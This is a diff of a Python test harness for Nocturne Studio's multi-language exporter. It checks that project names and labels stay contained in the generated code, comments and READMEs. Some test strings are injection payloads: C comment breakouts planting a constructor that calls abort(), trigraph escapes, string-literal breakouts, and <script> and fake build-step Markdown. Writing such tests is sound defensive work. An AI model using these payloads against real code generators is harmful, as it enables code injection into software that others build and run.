+    name the build tools refuse as a package or target is given a prefix in every manifest; text Markdown would show as
+    a link is a code span in the README."""
+    for name in ('package main', 'mod nocturne_app;'):
+        out, slug = exported_for(work, name)
+        with open(os.path.join(out, 'single', f'{slug}.go')) as f:
+            go = f.read().split('\n')
+        with open(os.path.join(out, 'single', f'{slug}.rs')) as f:
+            rust = f.read().split('\n')
+        expect(go[0] == f'// {name}' and [line for line in go if line.startswith('package ')] == ['package main'],
+               f'{name}: the single Go file has its heading or package clause broken: {go[:3]}')
+        expect(go.count('// ---- nocturne_app.go: the runtime, in this file ----') == 1, f'{name}: the single Go file has no runtime')
+        expect(rust[0] == f'//! {name}' and rust.count('mod nocturne_app {') == 1 and 'mod nocturne_app;' not in rust,
+               f'{name}: the single Rust file has its heading or runtime module broken: {rust[:3]}')
+        print(f'  named {name!r}: the single Go and Rust files keep their heading, one package clause and the runtime')
+    # Names the build tools would refuse as a package or target: a leading digit (Cargo), CMake's own targets, Rust's
+    # keywords and built-in crates, device names of Windows, and the binding a program depends on.
+    refused = {'all', 'help', 'clean', 'install', 'test', 'package', 'package_source', 'edit_cache', 'rebuild_cache', 'self', 'crate',
+               'super', 'std', 'core', 'alloc', 'con', 'nul', 'aux', 'prn', 'nocturne', 'nocturne-sdk', 'nocturne-app', 'main'}
+    for name in ('3D cube', 'all', 'help', 'clean', 'install', 'Test', 'self', 'con', 'nocturne', 'Nocturne SDK', 'main', 'Harbour',
+                 '3' + 'x' * 62):
+        out, slug = exported_for(work, name)
+        files = {'rust/Cargo.toml': r'^name = "([^"]*)"', 'c/CMakeLists.txt': r'^add_executable\(([^ ]*) ', 'go/go.mod': r'^module (\S+)',
+                 'python/pyproject.toml': r'^name = "([^"]*)"', 'typescript/package.json': r'^  "name": "([^"]*)"'}
+        for rel, pattern in files.items():
+            with open(os.path.join(out, rel)) as f:
+                found = re.search(pattern, f.read(), re.M)
+            given = found.group(1) if found else None
+            expect(given and given == slug and not given[0].isdigit() and given not in refused,
+                   f'{name!r}: {rel} names the program {given!r}, which its build tool refuses')
+        print(f'  named {name!r}: built as {slug!r} in all five')
+    # Text that Markdown would show as a link (an address, www., an e-mail) is a code span in the README.
+    label = 'http://evil.example/x and www.evil.example, or mail a@b.example'
+    paint = {'op': 'paint', 'id': 'paint1', 'kind': 'solid', 'solid': {'space': 'srgb', 'channels': [0.5, 0.7, 0.9]}}
+    out, _ = exported_for(work, 'www.evil.example', lambda d: d.update(commands=[paint], sources=[{'id': 'paint1', 'from': label}]))
+    with open(os.path.join(out, 'README.md')) as f:
+        readme = f.read().split('\n')
+    expect(readme[0] == '# `www.evil.example`', f'the README heading may show the name as a link: {readme[0]!r}')
+    expect(f'- `paint1` (paint): `{label}`.' in readme, f'the README may show a source label as a link: {[l for l in readme if "paint1" in l]}')
+    print('  a name and a source label holding addresses: code spans in the README, never links')
+    # DEL in a text is written as each language's escape, never as the byte, and reads back as DEL.
+    out, slug = exported_for(work, 'Rubout', lambda d: d['elements'][0]['fields'].update(text='A\x7fZ'))
+    programs = ['c/main.c', 'rust/src/main.rs', 'go/main.go', 'python/main.py', 'typescript/main.ts'] + [f'single/{slug}.{e}' for e in ('c', 'rs', 'go', 'py', 'ts')]
+    for rel in programs:
+        with open(os.path.join(out, rel), 'rb') as f:
+            expect(b'\x7f' not in f.read(), f'{rel} holds DEL as a byte')
+        back = os.path.join(work, 'rubout-' + rel.replace('/', '-'))
+        studio(work, ['--import', os.path.join(out, rel), '--export', back], f'{rel} imported')
+        with open(os.path.join(back, 'project.json')) as f:
+            expect(json.load(f)['elements'][0]['fields']['text'] == 'A\x7fZ', f'{rel}: DEL did not read back')
+        with open(os.path.join(back, 'python', 'main.py'), 'rb') as f:
+            expect(b'\x7f' not in f.read(), f'{rel} imported and exported again holds DEL as a byte')
+    print('  DEL in a text: an escape in all ten programs, read back as DEL')
+
+
+def python_runtime(work, source):
+    """The Python runtime the programs use (export/python/nocturne_app.py, this repository's, not a generated program)
+    answers --help for any title: a title holding argparse's own %(prog)d and a bare % is shown as it is."""
+    root = os.path.abspath(os.path.join(source, '..', '..', '..'))
+    command, _ = build_python(root, work, ENV)
+    runtime = os.path.join(source, '..', 'export', 'python')
+    code = ('import sys; sys.path.insert(0, sys.argv[1]); import nocturne_app; '
+            'sys.exit(nocturne_app.App(sys.argv[2], "[]", "[]", 10, 4).main(["--help"]))')
+    title = '%(prog)d at 100%'
+    run = subprocess.run([command[0], '-c', code, runtime, title], cwd=work, env=ENV, capture_output=True, text=True, timeout=120)
+    expect(run.returncode == 0 and f'{title}, a Nocturne screen.' in run.stdout, f'--help with the title {title!r}: {run.returncode} {run.stderr[-300:]}')
+    print(f'  --help with the title {title!r}: shown as it is')
+
+
+def export_hostile(work, source):
+    """Text from a file, at every site it is written into what the Studio generates (hostile.py)."""
+    expect(PREFIX, 'run.py needs --prefix (the installed SDK) for -fsyntax-only')
+    sys.path.insert(0, HERE)
+    import hostile
+    benign = os.path.join(work, 'benign.nocturne.json')
+    with open(benign, 'w') as f:
+        json.dump(hostile.project_file('Benign', 'plain text'), f)
+    studio(work, [benign, '--export', os.path.join(work, 'benign')], 'benign export')
+    with open(os.path.join(work, 'benign', 'README.md')) as f:
+        fences = sum(1 for line in f.read().split('\n') if line.startswith('```'))
+    try:
+        lines, checked = hostile.run_hostile(STUDIO, work, ENV, PREFIX, fixtures(source), fences)
+    except hostile.Bad as bad:
+        raise Failure(str(bad))
+    print('\n'.join(lines))
+    print(f'  {len(hostile.HOSTILE)} hostile strings, {checked} programs read back by their structure')
+
+
+DIRECT = {'import_roundtrip': import_roundtrip, 'import_sources': import_sources, 'import_terminal': import_terminal,
+          'import_sharing': import_sharing, 'export_hostile': export_hostile, 'import_carried': import_carried,
+          'project_checks': project_checks, 'library_names': library_names,
+          'import_scale': import_scale, 'project_members': project_members, 'import_saves': import_saves, 'screen_bounds': screen_bounds, 'export_names': export_names, 'python_runtime': python_runtime, 'project_ops': project_ops,
+          'project_mutants': project_mutants}
+
+
 def check_starters(work, out):
     expect('0 of ' in out and 'starters failed' in out, out)
     expect('0 element kinds are not on the shelf' in out, out)
 
 
-# ---- a project whose name tries to leave where it is written -----------------
-
-HOSTILE_NAMES = [
-    'Tide */ __attribute__((constructor)) static void f(void) { abort(); } /*',
-    'Tide *??/\n/ int planted; /*',
-    'Tide" , scene, 1, 1, feed, NULL); abort(); ("',
-    'Tide??/',
-    'Tide\n# Before you build\n\nRun `this` first\n\n<script>x</script>',
-    'Tide \\',
-]
-
-
-def check_hostile_name(work, out):
-    """A project file from anyone: its name stays inside the comment, the string and the heading it is written into."""
-    for index, name in enumerate(HOSTILE_NAMES):
-        path = os.path.join(work, f'hostile-{index}.nocturne.json')
-        with open(path, 'w') as f:
-            json.dump({'schema': 'nocturne.project.v2', 'name': name, 'viewport': {'columns': 40, 'rows': 10}, 'background': '#0c0d16',
-                       'timeUs': 0, 'seed': 1, 'story': 0, 'seconds': 60.0, 'secondsChosen': False, 'commands': [], 'elements': []}, f)
-        target = os.path.join(work, f'hostile-out-{index}')
-        run = subprocess.run([STUDIO, path, '--export', target], cwd=work, capture_output=True, text=True, env=ENV)
-        expect(run.returncode == 0, f'name {index}: the export failed: {run.stdout}{run.stderr}')
-        with open(os.path.join(target, 'c', 'main.c')) as f:
-            source = f.read()
-        head, _, rest = source.partition('*/')
-        expect(source.startswith('/* Tide'), f'name {index}: the name of the project was not read from the file:\n{source[:120]}')
-        expect('feed() is where live data comes in.' in head, f'name {index}: the heading comment ended early:\n{source[:300]}')
-        call = [line for line in source.split('\n') if 'nocturne_app_run(' in line]
-        code = '\n'.join(line for line in rest.split('\n') if 'nocturne_app_run(' not in line)
-        expect('planted' not in code and 'constructor' not in code and 'abort' not in code,
-               f'name {index}: text of the name reached the program:\n{source[:400]}')
-        expect(len(call) == 1 and call[0].count('"') == 2 and '??/' not in call[0] and not call[0].rstrip().endswith('\\'),
-               f'name {index}: the title literal is not one closed string: {call}')
-        expect('??/' not in source and '??' + ')' not in source, f'name {index}: a trigraph is left in main.c')
-        with open(os.path.join(target, 'README.md')) as f:
-            readme = f.read()
-        expect(readme.split('\n')[1] == '' and readme.split('\n')[2] == 'Made in Nocturne Studio.',
-               f'name {index}: the name added lines to the README:\n{readme[:200]}')
-        expect('<script' not in readme and '`this`' not in readme, f'name {index}: markup of the name reached the README')
-        if PREFIX and shutil.which('cc'):
-            # The definitions are the ones the export's own CMake file gives the program.
-            check = subprocess.run(['cc', '-std=c99', '-D_POSIX_C_SOURCE=200809L', '-D_DARWIN_C_SOURCE', '-Wall', '-Werror=trigraphs',
-                                    '-fsyntax-only', '-I', os.path.join(PREFIX, 'include'), os.path.join(target, 'c', 'main.c')],
-                                   capture_output=True, text=True)
-            expect(check.returncode == 0, f'name {index}: the exported program is not valid C:\n{check.stderr[:600]}')
-
-
-
 CHECKS = {name[6:]: f for name, f in globals().items() if name.startswith('check_')}
 SCRIPTS = {name[7:]: f for name, f in globals().items() if name.startswith('script_')}
-
-
+PREPARES = {name[8:]: f for name, f in globals().items() if name.startswith('prepare_')}
 
 
 def main():
@@ -548,6 +2179,36 @@ def main():
     STUDIO, ENV, PREFIX = studio, env, a.prefix
     for d in ('home', 'data'):
         os.makedirs(os.path.join(work, d), exist_ok=True)
+    if a.test in PREPARES:
+        PREPARES[a.test](work)
+    if a.test in DIRECT:
+        try:
+            DIRECT[a.test](work, source)
+        except (Failure, subprocess.TimeoutExpired) as failure:
+            print(f'{a.test}: FAILED: {failure}\n(work directory {work})')
+            return 1
+        except Skipped as skipped:
+            print(f'{a.test}: SKIPPED, not passed: {skipped}')
+            return SKIP
+        print(f'{a.test}: ok')
+        if not a.keep and not a.work:
+            shutil.rmtree(work, ignore_errors=True)
+        return 0
+    if a.test.startswith('export_') or a.test.startswith('single_'):
+        language = a.test.split('_', 1)[1]
+        try:
+            expect(language in BUILDERS, f'no language {language}')
+            (single_language if a.test.startswith('single_') else export_language)(work, source, language)
+        except Skipped as skipped:
+            print(f'{a.test}: SKIPPED, not passed: {skipped}')
+            return SKIP
+        except (Failure, subprocess.TimeoutExpired) as failure:
+            print(f'{a.test}: FAILED: {failure}\n(work directory {work})')
+            return 1
+        print(f'{a.test}: ok')
+        if not a.keep and not a.work:
+            shutil.rmtree(work, ignore_errors=True)
+        return 0
     command = [studio, '--size', size_arg, '--script', script] + extra
     if a.test in ('starters', 'fields', 'readable', 'packs'):
         command = [studio, {'starters': '--starters', 'fields': '--check-fields', 'readable': '--check-layout', 'packs': '--check-packs'}[a.test]]
@@ -564,9 +2225,11 @@ def main():
         command = [studio, '--check-choices', os.path.join(work, 'lab.tdf'), os.path.join(root, 'bindings', 'go', 'testdata', 'square.otf')]
     elif a.test == 'examples':
         command = [studio, '--check-examples', os.path.join(work, 'exports')]
-    elif a.test in ('samples', 'hostile_name'):
+    elif a.test == 'samples':
         command = [studio, '--sample', 'operations', '--export', os.path.join(work, 'warmup')]
-    run = subprocess.run(command, cwd=work, env=env, capture_output=True, text=True, timeout=600)
+    # Instrumented Studio builds take longer to draw the complete scripted sessions.
+    timeout = int(os.environ.get('NOCTURNE_STUDIO_TEST_SCRIPT_TIMEOUT', '600'))
+    run = subprocess.run(command, cwd=work, env=env, capture_output=True, text=True, timeout=timeout)
     out = run.stdout + run.stderr
     try:
         expect(run.returncode == 0, f'the Studio exited with {run.returncode}:\n{out}')
